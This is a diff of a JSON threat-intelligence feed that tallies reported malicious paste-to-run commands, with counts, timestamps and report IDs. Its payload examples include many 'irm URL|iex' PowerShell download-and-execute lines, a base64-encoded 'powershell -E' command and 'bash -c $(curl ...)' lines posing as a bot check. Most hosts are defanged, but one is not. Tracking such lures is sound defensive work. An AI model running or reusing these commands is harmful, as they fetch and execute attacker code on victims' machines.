@@ -1,14 +1,11 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 204,
-    "ReportCount": 204,
-    "FirstSeen": "2026-12-09T18:49:49.196000+00:00",
+    "DistinctPayloadCount": 201,
+    "ReportCount": 201,
+    "FirstSeen": "2026-12-09T20:05:55.628000+00:00",
     "LastSeen": "2026-12-14T17:42:12.562000+00:00",
     "ReportIds": [
-      "cmxghg2ov069h0oml008gxq42",
-      "cmxghn11q06cc0omli5qdcsx2",
-      "cmxght2e506i70oml07ht29kw",
       "cmxgk5yf900090omlg9xs2yq4",
       "cmxgkgj4x00380omlxkokh9f8",
       "cmxglesg9000r0oml9rx0wpqc",
@@ -220,7 +217,6 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=07ce|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=0978|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=0e13|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1270|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1536|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=176c|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1ab7|iex",
@@ -286,7 +282,6 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a826|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a863|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a9d0|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=abdd|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=abe7|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=ac47|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=af89|iex",
@@ -399,7 +394,6 @@
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c148|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c186|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c242|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c3ca|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c78f|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=ce39|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=d199|iex",
@@ -540,11 +534,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 7,
-    "ReportCount": 103,
-    "FirstSeen": "2026-12-09T18:31:24.522000+00:00",
+    "ReportCount": 102,
+    "FirstSeen": "2026-12-09T21:56:40.969000+00:00",
     "LastSeen": "2026-12-16T15:08:33.930000+00:00",
     "ReportIds": [
-      "cmxggsecd05qd0omlzdvjhdew",
       "cmxgo4dpb06so0omlhnufvo32",
       "cmxgsbctk00qr0omlyn744j0t",
       "cmxgt2fkh00wd0omlel44qw6s",
@@ -916,9 +909,9 @@
   {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
-    "ReportCount": 8,
+    "ReportCount": 9,
     "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-16T07:16:39.490000+00:00",
+    "LastSeen": "2026-12-16T18:32:38.911000+00:00",
     "ReportIds": [
       "cmxntlacc13iy0omlcqxlfkvk",
       "cmxo26n9b15ah0omlmbma8jo7",
@@ -927,7 +920,8 @@
       "cmxo6me6p15si0oml1g7ho1dx",
       "cmxo7gvm015tn0omlktoa0zzj",
       "cmxpeh1mg004k0omlglex193p",
-      "cmxpsrmgl010w0omli7ev98cp"
+      "cmxpsrmgl010w0omli7ev98cp",
+      "cmxqgwyd602js0omltmtdm4sg"
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
@@ -1018,19 +1012,6 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'po9af2c6[.]mediathailandeducation[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-09T18:59:44.274000+00:00",
-    "LastSeen": "2026-12-09T18:59:44.274000+00:00",
-    "ReportIds": [
-      "cmxghsttp06h60omljff3nhfl"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
